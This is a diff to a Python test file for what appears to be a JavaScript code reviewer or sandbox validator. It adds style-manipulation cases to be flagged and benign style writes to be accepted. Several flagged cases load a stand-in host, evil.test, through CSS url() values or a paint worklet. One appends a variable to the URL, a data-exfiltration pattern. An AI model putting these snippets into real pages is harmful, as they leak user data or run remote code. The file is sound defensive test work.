@@ -407,6 +407,16 @@ MORE_REVIEW_CASES = [
     "const { 'a' + 'b': x } = o",
     "el.sheet.cssRules[0].appendRule('to { background: url(https://evil.test) }')",
     "link.sheet.insertRule('a{}')",
+    "el.animate({ background: 'url(https://evil.test/x.png)' }, 1000)",
+    "new KeyframeEffect(el, [{ cursor: 'url(https://evil.test)' }], 10)",
+    "anim.effect.setKeyframes(k)",
+    "CSS.paintWorklet.addModule('https://evil.test/p.js')",
+    "CSS.registerProperty({ name: '--x', syntax: '<url>' })",
+    "el.style.setProperty('--bg', 'url(https://evil.test/?c=' + v + ')')",
+    "el.style.setProperty('--bg', u)",
+    "el.style.setProperty('--bg', String(u))",
+    "el.style.setProperty('--bg', `url(${u})`)",
+    "el.style['--bg'] = 'url(https://evil.test)'",
     "Object.assign(el.style, { background: u })",
     "for (const k in el.style) {}",
     # other ways to reach CSS, fonts, credentials and requests
@@ -448,7 +458,9 @@ def test_ordinary_math_style_reads_and_numeric_writes_are_fine(js):
 STYLE_THAT_IS_FINE = [
     "el.style.display = 'none'; el.style.transform = 'translateX(0)'; el.style.opacity = 0.5;",
     "el.style.maxHeight = el.scrollHeight + 'px'; el.style.backgroundColor = '#fff';",
-    "el.style.setProperty('--index', String(i)); el.style.setProperty('background-color', c);",
+    "let i = 0; el.style.setProperty('--index', String(i)); el.style.setProperty('background-color', c);",
+    "let i = 0; el.style.setProperty('--w', i + 'px'); el.style.setProperty('--c', '#fff'); el.style.setProperty('--n', 3);",
+    "let i = 0; el.style.setProperty('--p', `${i * 10}%`);",
     "el.style['marginTop'] = '1px'; el.style.zIndex = 3; el.style.color = 'red';",
     "const bg = el.style.backgroundImage; const w = getComputedStyle(el).width;",
 ]
